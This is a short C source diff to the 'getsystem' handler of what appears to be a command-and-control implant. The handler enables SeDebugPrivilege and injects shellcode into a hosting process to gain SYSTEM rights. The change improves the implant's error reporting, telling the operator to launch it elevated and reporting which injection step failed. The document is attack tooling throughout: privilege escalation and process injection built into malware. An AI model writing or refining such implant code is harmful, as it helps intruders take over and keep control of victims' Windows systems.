@@ -201,8 +201,8 @@ int handle_getsystem(const sliver_envelope_t *req, sliver_buf_t *out) {
   }
   if (sliver_priv_enable("SeDebugPrivilege") != 0) {
     (void)snprintf(err, sizeof(err),
-                   "getsystem: SeDebugPrivilege unavailable (win32 %lu); run the implant as an "
-                   "administrator",
+                   "getsystem: SeDebugPrivilege unavailable (win32 %lu); this token does not hold "
+                   "it (filtered administrator token) - start the implant elevated",
                    sliver_token_last_error());
     return sliver_empty_response_encode(out, err);
   }
@@ -214,8 +214,9 @@ int handle_getsystem(const sliver_envelope_t *req, sliver_buf_t *out) {
     return sliver_empty_response_encode(out, err);
   }
   if (sliver_inject_shellcode(pid, payload, payload_len, 0) != 0) {
-    (void)snprintf(err, sizeof(err), "getsystem: injection into %s (pid %lu) failed",
-                   hosting, (unsigned long)pid);
+    (void)snprintf(err, sizeof(err), "getsystem: %s into %s (pid %lu) failed (win32 %lu)",
+                   sliver_inject_last_step(), hosting, (unsigned long)pid,
+                   sliver_inject_last_error());
     return sliver_empty_response_encode(out, err);
   }
   LOG_DEBUG("getsystem: payload injected into %s (pid %lu)", hosting, (unsigned long)pid);
